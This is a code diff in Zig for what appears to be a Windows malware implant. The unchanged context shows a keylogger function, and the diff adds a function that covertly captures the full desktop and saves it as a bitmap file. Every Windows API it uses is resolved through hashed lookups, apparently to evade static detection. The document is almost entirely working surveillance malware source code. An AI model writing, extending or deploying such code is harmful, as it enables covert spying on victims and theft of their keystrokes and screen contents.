@@ -4,6 +4,11 @@ const syscalls = root.core.syscalls;
 const dbg = root.common.dbg;
 const windows = root.common.windows;
 
+// Constants for Screen Capture
+const SRCCOPY: u32 = 0x00CC0020;
+const BI_RGB: u32 = 0;
+const DIB_RGB_COLORS: u32 = 0;
+
 pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
     var buffer = std.ArrayList(u8).init(allocator);
     defer buffer.deinit();
@@ -40,4 +45,89 @@ pub fn startKeylogger(allocator: std.mem.Allocator, duration_secs: u32) !void {
         const pSleep: *const fn (u32) callconv(root.common.WINAPI) void = @ptrCast(root.api.resolver.resolveAPI(root.api.resolver.H_KERNEL32, root.api.resolver.additiveHash("Sleep")) orelse return error.MissingAPI);
         pSleep(10);
     }
+}
+
+pub fn takeScreenshot() !void {
+    dbg("Initiating Screen Capture...", .{});
+
+    // 1. Resolve APIs
+    const hUser32 = root.api.resolver.H_USER32;
+    const hGdi32 = root.api.resolver.H_GDI32;
+    const hKernel32 = root.api.resolver.H_KERNEL32;
+
+    const pGetDesktopWindow: *const fn () callconv(root.common.WINAPI) windows.HWND = @ptrCast(root.api.resolver.resolveAPI(hUser32, root.api.resolver.additiveHash("GetDesktopWindow")) orelse return error.MissingAPI);
+    const pGetWindowDC: *const fn (?windows.HWND) callconv(root.common.WINAPI) ?windows.HDC = @ptrCast(root.api.resolver.resolveAPI(hUser32, root.api.resolver.additiveHash("GetWindowDC")) orelse return error.MissingAPI);
+    const pGetSystemMetrics: *const fn (i32) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hUser32, root.api.resolver.additiveHash("GetSystemMetrics")) orelse return error.MissingAPI);
+    const pReleaseDC: *const fn (?windows.HWND, windows.HDC) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hUser32, root.api.resolver.additiveHash("ReleaseDC")) orelse return error.MissingAPI);
+
+    const pCreateCompatibleDC: *const fn (?windows.HDC) callconv(root.common.WINAPI) ?windows.HDC = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("CreateCompatibleDC")) orelse return error.MissingAPI);
+    const pCreateCompatibleBitmap: *const fn (windows.HDC, i32, i32) callconv(root.common.WINAPI) ?windows.HBITMAP = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("CreateCompatibleBitmap")) orelse return error.MissingAPI);
+    const pSelectObject: *const fn (windows.HDC, windows.HGDIOBJ) callconv(root.common.WINAPI) ?windows.HGDIOBJ = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("SelectObject")) orelse return error.MissingAPI);
+    const pBitBlt: *const fn (windows.HDC, i32, i32, i32, i32, windows.HDC, i32, i32, u32) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("BitBlt")) orelse return error.MissingAPI);
+    const pGetDIBits: *const fn (windows.HDC, windows.HBITMAP, u32, u32, ?*anyopaque, *windows.BITMAPINFO, u32) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("GetDIBits")) orelse return error.MissingAPI);
+    const pDeleteDC: *const fn (windows.HDC) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("DeleteDC")) orelse return error.MissingAPI);
+    const pDeleteObject: *const fn (windows.HGDIOBJ) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hGdi32, root.api.resolver.additiveHash("DeleteObject")) orelse return error.MissingAPI);
+
+    const pCreateFileW: *const fn ([*:0]const u16, u32, u32, ?*anyopaque, u32, u32, ?windows.HANDLE) callconv(root.common.WINAPI) windows.HANDLE = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("CreateFileW")) orelse return error.MissingAPI);
+    const pWriteFile: *const fn (windows.HANDLE, ?*const anyopaque, u32, ?*u32, ?*anyopaque) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("WriteFile")) orelse return error.MissingAPI);
+    const pCloseHandle: *const fn (windows.HANDLE) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("CloseHandle")) orelse return error.MissingAPI);
+    const pHeapAlloc: *const fn (windows.HANDLE, u32, usize) callconv(root.common.WINAPI) ?*anyopaque = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("HeapAlloc")) orelse return error.MissingAPI);
+    const pHeapFree: *const fn (windows.HANDLE, u32, ?*anyopaque) callconv(root.common.WINAPI) i32 = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("HeapFree")) orelse return error.MissingAPI);
+    const pGetProcessHeap: *const fn () callconv(root.common.WINAPI) windows.HANDLE = @ptrCast(root.api.resolver.resolveAPI(hKernel32, root.api.resolver.additiveHash("GetProcessHeap")) orelse return error.MissingAPI);
+
+    // 2. Capture Screen
+    const hDesktop = pGetDesktopWindow();
+    const hdcScreen = pGetWindowDC(hDesktop) orelse return error.CaptureFailed;
+    defer _ = pReleaseDC(hDesktop, hdcScreen);
+
+    const nWidth = pGetSystemMetrics(0); // SM_CXSCREEN
+    const nHeight = pGetSystemMetrics(1); // SM_CYSCREEN
+
+    const hdcMemDC = pCreateCompatibleDC(hdcScreen) orelse return error.CaptureFailed;
+    defer _ = pDeleteDC(hdcMemDC);
+
+    const hbmScreen = pCreateCompatibleBitmap(hdcScreen, nWidth, nHeight) orelse return error.CaptureFailed;
+    defer _ = pDeleteObject(hbmScreen);
+    
+    _ = pSelectObject(hdcMemDC, hbmScreen);
+    _ = pBitBlt(hdcMemDC, 0, 0, nWidth, nHeight, hdcScreen, 0, 0, SRCCOPY);
+
+    // 3. Prepare Bitmap Headers
+    var bmi: windows.BITMAPINFO = undefined;
+    @memset(std.mem.asBytes(&bmi), 0);
+    bmi.bmiHeader.biSize = @sizeOf(windows.BITMAPINFOHEADER);
+    bmi.bmiHeader.biWidth = nWidth;
+    bmi.bmiHeader.biHeight = nHeight;
+    bmi.bmiHeader.biPlanes = 1;
+    bmi.bmiHeader.biBitCount = 24;
+    bmi.bmiHeader.biCompression = BI_RGB;
+
+    const scanline_bits = nWidth * 24 + 31;
+    const aligned_scanline = @divTrunc(scanline_bits, 32) * 4;
+    const dwBmpSize = @as(usize, @intCast(aligned_scanline)) * @as(usize, @intCast(nHeight));
+    
+    const hHeap = pGetProcessHeap();
+    const pPixels = pHeapAlloc(hHeap, 0, dwBmpSize) orelse return error.OutOfMemory;
+    defer _ = pHeapFree(hHeap, 0, pPixels);
+
+    _ = pGetDIBits(hdcMemDC, hbmScreen, 0, @intCast(nHeight), pPixels, &bmi, DIB_RGB_COLORS);
+
+    var bfh: windows.BITMAPFILEHEADER = undefined;
+    bfh.bfType = 0x4D42; // 'BM'
+    bfh.bfOffBits = @sizeOf(windows.BITMAPFILEHEADER) + @sizeOf(windows.BITMAPINFOHEADER);
+    bfh.bfSize = @as(u32, @intCast(bfh.bfOffBits)) + @as(u32, @intCast(dwBmpSize));
+    bfh.bfReserved1 = 0;
+    bfh.bfReserved2 = 0;
+
+    // 4. Save to File
+    const filename = std.unicode.utf8ToUtf16LeStringLiteral("screenshot.bmp");
+    const hFile = pCreateFileW(filename, 0x40000000, 1, null, 2, 128, null); // GENERIC_WRITE, FILE_SHARE_READ, CREATE_ALWAYS
+    if (@intFromPtr(hFile) == @as(usize, 0xFFFFFFFFFFFFFFFF)) return error.FileAccessDenied;
+    defer _ = pCloseHandle(hFile);
+
+    _ = pWriteFile(hFile, &bfh, @sizeOf(windows.BITMAPFILEHEADER), null, null);
+    _ = pWriteFile(hFile, &bmi.bmiHeader, @sizeOf(windows.BITMAPINFOHEADER), null, null);
+    _ = pWriteFile(hFile, pPixels, @as(u32, @intCast(dwBmpSize)), null, null);
+
+    dbg("Screen Capture saved to screenshot.bmp", .{});
 }
